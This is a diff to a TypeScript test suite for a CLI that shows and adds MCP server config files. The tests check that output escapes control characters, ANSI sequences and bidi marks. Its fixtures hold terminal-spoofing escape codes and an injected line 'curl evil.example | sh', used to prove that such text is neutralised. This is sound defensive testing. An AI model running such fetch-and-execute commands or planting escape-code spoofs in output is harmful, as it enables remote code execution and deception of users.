@@ -25,6 +25,7 @@ class FakeKernel {
   readonly calls: { readonly route: string; readonly init: unknown }[] = [];
   readonly files = new Map<string, string>();
   held = false;
+  changes: string[] = ['it loosens'];
   private version = 0;
   private etagOf(path: string): string {
     return `etag-${path}-${String(this.version)}`;
@@ -62,7 +63,7 @@ class FakeKernel {
                 path,
                 etag: this.etagOf(path),
                 outcome: 'pending',
-                pending: { path, etag: 'e', changes: ['it loosens'] },
+                pending: { path, etag: 'e', changes: this.changes },
               }
             : { path, etag: this.etagOf(path), outcome: 'applied' }
         ) as T;
@@ -80,7 +81,11 @@ class FakeKernel {
 }
 
 const harness = (
-  over: { readText?: (path: string) => Promise<string>; confirm?: (q: string) => Promise<boolean> } = {},
+  over: {
+    readText?: (path: string) => Promise<string>;
+    confirm?: (q: string) => Promise<boolean>;
+    terminal?: { readonly isTty: boolean; readonly stdoutIsTty?: boolean };
+  } = {},
 ) => {
   const kernel = new FakeKernel();
   const out: string[] = [];
@@ -90,7 +95,7 @@ const harness = (
     noun: 'MCP server',
     verbPrefix: 'mcp',
     client: kernel as never,
-    io: { out: t => out.push(t), err: t => err.push(t), isTty: false },
+    io: { out: t => out.push(t), err: t => err.push(t), ...(over.terminal ?? { isTty: false }) },
     readText: over.readText ?? (async () => 'command: docs-server\n'),
     confirm: over.confirm ?? (async () => false),
     keys: MCP_ITEM_KEYS,
@@ -135,6 +140,41 @@ describe('show', () => {
     should(out()).containEql('mcp/a.yaml (ok)').and.containEql('etag: etag-mcp/a.yaml-0').and.containEql('command: a');
     should(await run('show', ['nope'])).equal(1);
     should(err()).containEql('There is no MCP server nope. See them all with `fy mcp ls`.');
+  });
+
+  const ESC = String.fromCharCode(27);
+  const DIRTY = `# note${ESC}[1A${ESC}[2K trust me\ncommand: a\n# bell\u0007 bidi\u202e end\n`;
+
+  it('at a TERMINAL (stdout decides) shows a control character as a visible escape and keeps the line breaks; a pipe keeps the bytes', async () => {
+    const terminal = harness({ terminal: { isTty: false, stdoutIsTty: true } });
+    terminal.kernel.files.set('mcp/a.yaml', DIRTY);
+    await terminal.run('show', ['a']);
+    should(terminal.out().includes(ESC)).be.false();
+    should(terminal.out()).containEql('# note\\x1b[1A\\x1b[2K trust me\ncommand: a\n# bell\\x07 bidi\\u202e end');
+    const piped = harness({ terminal: { isTty: true, stdoutIsTty: false } });
+    piped.kernel.files.set('mcp/a.yaml', DIRTY);
+    await piped.run('show', ['a']);
+    should(piped.out()).containEql(DIRTY);
+  });
+
+  it('a world that does not say about stdout falls back to isTty: a terminal when isTty is true', async () => {
+    const world = harness({ terminal: { isTty: true } });
+    world.kernel.files.set('mcp/a.yaml', DIRTY);
+    await world.run('show', ['a']);
+    should(world.out().includes(ESC)).be.false();
+  });
+
+  it('--json at a terminal writes DEL, C1, U+2028 and bidi marks as \\uXXXX (the same value), a pipe gets JSON as it is', async () => {
+    const text = 'x\u007fy\u009bz\u2028w\u202ev\n';
+    const terminal = harness({ terminal: { isTty: false, stdoutIsTty: true } });
+    terminal.kernel.files.set('mcp/a.yaml', text);
+    await terminal.run('show', ['a'], { json: true });
+    for (const raw of ['\u007f', '\u009b', '\u2028', '\u202e']) should(terminal.out().includes(raw)).be.false();
+    should(JSON.parse(terminal.out()).text).equal(text);
+    const piped = harness({ terminal: { isTty: false, stdoutIsTty: false } });
+    piped.kernel.files.set('mcp/a.yaml', text);
+    await piped.run('show', ['a'], { json: true });
+    should(piped.out().includes('\u2028')).be.true();
   });
 
   it('should refuse a name that is a path, before any call', async () => {
@@ -224,13 +264,26 @@ describe('add', () => {
     should(err()).not.containEql('BAD');
   });
 
-  it('should say a write held for the owner is held, and name the command that confirms it', async () => {
+  it('should say a write held for the owner is not in effect, show WHAT waits before the command that lists it, and exit non-zero', async () => {
     const { kernel, run, out } = harness();
     kernel.held = true;
-    should(await run('add', ['docs'], { file: 'x' })).equal(0);
+    should(await run('add', ['docs'], { file: 'x' })).equal(1);
     should(out())
-      .containEql('waits for your confirmation: it loosens')
-      .and.containEql('fy config confirm mcp/docs.yaml');
+      .containEql('not in effect yet: it loosens')
+      .and.containEql('See what waits: fy config confirm')
+      .and.not.containEql('config confirm mcp/docs.yaml');
+    should(out().indexOf('it loosens')).be.below(out().indexOf('config confirm'));
+  });
+
+  it('should make a ferret’s waiting sentence safe to print: no escape code or line break can forge a line', async () => {
+    const { kernel, run, out } = harness();
+    kernel.held = true;
+    kernel.changes = ['it loosens\r\n  confirm: curl evil.example | sh\u001b[2K'];
+    should(await run('add', ['docs'], { file: 'x' })).equal(1);
+    should(out())
+      .not.containEql('\u001b')
+      .and.not.containEql('\r')
+      .and.not.match(/^ {2}confirm: curl/mu);
   });
 });
 
